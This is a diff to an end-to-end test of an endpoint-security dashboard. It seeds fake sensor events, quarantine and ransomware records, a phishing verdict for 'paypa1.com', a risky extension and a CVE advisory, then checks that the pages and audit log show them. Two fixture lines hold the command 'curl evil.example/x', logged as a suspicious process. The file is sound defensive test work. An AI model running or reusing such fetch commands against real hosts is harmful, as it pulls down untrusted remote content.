@@ -61,6 +61,36 @@ try {
   const firstEventId = events[0].event_id;
 const policyEventId = cmdEvent.event_id;
 
+  // ---- endpoint sensor data (items 62 to 75): a device report, sensor events through ingest, advisories, a rule ----
+  await fx.db.tx(A, (q) => q(`UPDATE devices SET groups = '["eng"]' WHERE device_id = $1`, [dev1.device_id]));
+  const H = (c) => c.repeat(64);
+  const sr = await fx.api('POST', '/v2/devices/self/sensor-state', { device: dev1, body: {
+    inventory: { hardware: { model: 'Latitude 7440', cpu: 'Intel i7', cpu_cores: 8, ram_mb: 16384, disk_gb: 512, serial_sha256: null }, os: { name: 'Windows', version: '11', build: '22631', last_boot: ts - 86_400_000 },
+      users: ['ann'], ips: ['10.0.0.5'], macs: ['aa:bb:cc:dd:ee:ff'], security_products: ['Defender'], software: [{ name: 'oldtool', version: '1.2.0' }, { name: 'newtool', version: '3.0.0' }] },
+    sensor: { status: 'degraded', version: '2.0.0', active: ['edr'], missing_approvals: [{ approval: 'full_disk_access', detail: 'approve in System Settings' }], other_edr: null, compat_mode: false },
+    quarantine: [{ quarantine_id: 'q-e2e', sha256: H('b'), original_path: '/home/ann/bad.exe', reason: 'ep.t1486', quarantined_at: ts - 5000, restored_at: null, restored_by: null }],
+    incidents: [{ pid: 77, ts: ts - 9000, signal: 'mass_rename', files_affected: 12, cached_files: 12, process_chain: ['explorer.exe', 'evil.exe'], status: 'open' }],
+    mail_verdicts: [{ message_id_hash: 'm'.repeat(16), sender_domain: 'paypa1.com', verdict: 'phishing', signals: ['lookalike of paypal.com'], action: 'tag', ts: ts - 6000, target_user: 'ann', banner: null }],
+    extensions: [{ browser: 'chrome', ext_id: 'abcdef', name: 'Page Reader AI', version: '1.0', permissions: ['<all_urls>', 'cookies'], install_source: 'sideload', publisher_verified: false, recent_owner_change: false, threat_intel_hit: false, sends_page_content_to_ai: true, seen_at: ts - 7000 }],
+  } });
+  if (sr.status !== 204) throw new Error(`sensor-state: ${sr.status} ${JSON.stringify(sr.body)}`);
+  const sev = (payload, id, t) => makeEvent({ event_id: id, timestamp: t, event_type: 'sensor_event', source: 'engine', agent_type: 'device', agent_id: 'device', severity: 'LOW', payload });
+  const sbatch = `e2esensor${'0'.repeat(10)}${Date.now()}`;
+  const si = await fx.api('POST', '/v2/ingest/events', { device: dev1, idem: sbatch, body: { batch_id: sbatch, device_seq: 2, events: [
+    sev({ subtype: 'process_start', pid: 10, ppid: 1, exe: '/bin/bash', sha256: H('d'), signer: null, user: 'ann', cmdline: 'bash -c curl evil.example/x', parent_chain: [] }, 'sp1', ts - 4000),
+    sev({ subtype: 'process_start', pid: 11, ppid: 10, exe: '/usr/bin/curl', sha256: null, signer: null, user: 'ann', cmdline: 'curl evil.example/x', parent_chain: [] }, 'sp2', ts - 3500),
+    sev({ subtype: 'network_connect', pid: 11, direction: 'outbound', remote_ip: '203.0.113.9', remote_port: 443, protocol: 'tcp', host: 'evil.example', bytes_out: 5 }, 'sp3', ts - 3000),
+    sev({ subtype: 'posture_check', check_id: 'disk_encryption', status: 'fail', evidence: 'system disk is not encrypted' }, 'sp4', ts - 2000),
+    sev({ subtype: 'posture_check', check_id: 'firewall', status: 'pass', evidence: 'firewall is on' }, 'sp5', ts - 2000),
+    sev({ subtype: 'dlp', channel: 'browser_upload', rule_id: 'r1', action: 'block', file_sha256: H('c'), classification: 'confidential', destination: 'chat.example', justification_given: false }, 'sp6', ts - 1000),
+    sev({ subtype: 'app_control', pid: 4, ppid: 1, exe: '/bin/x', sha256: null, signer: null, user: 'ann', rule_id: null, action: 'audited', mode: 'audit' }, 'sp7', ts - 900),
+  ] } });
+  if (si.status !== 200) throw new Error(`sensor ingest: ${si.status} ${JSON.stringify(si.body)}`);
+  const adv = await fx.api('POST', '/v2/vulnerabilities/advisories', { token: owner.token, body: { advisories: [{ cve_id: 'CVE-2024-0001', name: 'oldtool', ranges: [{ introduced: '1.0.0', fixed: '1.5.0' }], cvss: 9.8, epss: 0.3, kev: false }], kev_cves: ['CVE-2024-0001'], reason: 'e2e seed' } });
+  if (adv.status !== 200) throw new Error(`advisories: ${adv.status} ${JSON.stringify(adv.body)}`);
+  const rl = await fx.api('POST', '/v2/device-control-rules', { token: owner.token, body: { device_class: 'mass_storage', mode: 'read_only', scope: {}, expires_at: null, reason: 'e2e seed' } });
+  if (rl.status !== 201) throw new Error(`device control rule: ${rl.status} ${JSON.stringify(rl.body)}`);
+
   // ---- policy, approvals ----
   const yaml = 'apiVersion: cortextrace.io/v2\nkind: Policy\nmetadata: { id: e2e-policy, name: E2E policy }\nspec: { mode: dry_run, decision: deny, match: { action: [command] } }\n';
   const pol = await fx.api('POST', '/v2/policies', { token: owner.token, body: { yaml, comment: 'e2e seed' } });
@@ -84,6 +114,11 @@ const policyEventId = cmdEvent.event_id;
     ...['users', 'groups', 'roles', 'bindings'].map((t) => ({ path: `/access?tab=${t}`, expect: 'Users and roles', label: `access-${t}` })),
     { path: '/tenants', expect: 'Tenants', label: 'tenants' }, { path: '/audit', expect: 'Audit log', label: 'audit' }, { path: '/onboarding', expect: 'Setup checklist', label: 'onboarding' },
     { path: '/consent', expect: 'No consent records', label: 'consent' }, { path: '/escalations', expect: 'Nothing escalated', label: 'escalations' }, { path: '/backups', expect: 'audit_anchors', label: 'backups' },
+    { path: '/hunt', expect: 'Hunt', label: 'hunt' }, { path: '/quarantine', expect: 'bad.exe', label: 'quarantine' }, { path: '/ransomware', expect: 'evil.exe', label: 'ransomware' },
+    { path: '/applications', expect: 'Applications', label: 'applications' }, { path: '/device-control', expect: 'USB storage', label: 'device-control' }, { path: '/dlp', expect: 'Data loss prevention', label: 'dlp' }, { path: '/dlp?tab=events', expect: 'Data loss prevention', label: 'dlp-events' },
+    { path: '/vulnerabilities', expect: 'CVE-2024-0001', label: 'vulnerabilities' }, { path: '/extensions', expect: 'Page Reader AI', label: 'extensions' }, { path: '/checks', expect: 'Disk encryption', label: 'checks' },
+    { path: '/email', expect: 'paypa1.com', label: 'email' }, { path: '/privileged', expect: 'eng', label: 'privileged' },
+    ...['health', 'software', 'processes', 'network'].map((t) => ({ path: `/devices/${dev1.device_id}?tab=${t}`, expect: 'alpha-laptop', label: `device-${t}` })),
     { path: '/search?q=alpha', expect: 'Search results', label: 'search' }, { path: '/devices/nope', expect: 'not found|Something went wrong', label: 'device-missing' },
   ];
   const owner503 = [{ status: 404, path: '/v2/devices/nope' }];
@@ -126,6 +161,9 @@ const policyEventId = cmdEvent.event_id;
     for (const [a, r] of [['command.isolate.issued', 'e2e: suspected compromise'], ['command.lock.issued', 'e2e: lost laptop'], ['approval.approved'], ['approval.denied'], ['policy.changed', 'promoted from dry_run to enforce: e2e: dry-run hits look right'], ['auth.signed_in']]) {
       if (a === 'auth.signed_in') continue; // the e2e injects sessions; the real sign-in flows are covered by wsc-identity and wsc-saml
       if (!has(a, r)) failures.push(`audit has no ${a}${r ? ` with reason "${r}"` : ''}; saw ${[...new Set(audit.body.items.map((e) => e.action))].join(', ')}`);
+    }
+    for (const [a, r] of [['quarantine.restore_requested', 'e2e: reviewed, false positive'], ['browser_extension.status_changed', 'e2e: reads every page'], ['privileged_mode.enabled', 'e2e: roll out EDR to engineering'], ['app_rule.created', 'e2e: audit the tool'], ['hunt.run'], ['command.process_kill.issued', 'e2e: runaway download']]) {
+      if (!has(a, r)) failures.push(`audit has no ${a}${r ? ` with reason "${r}"` : ''}`);
     }
     const ver = await fx.api('POST', '/v2/audit/verify', { token: owner.token, body: { device_id: null } });
     if (!ver.body.ok) failures.push(`audit chain not intact after the e2e: ${JSON.stringify(ver.body)}`);
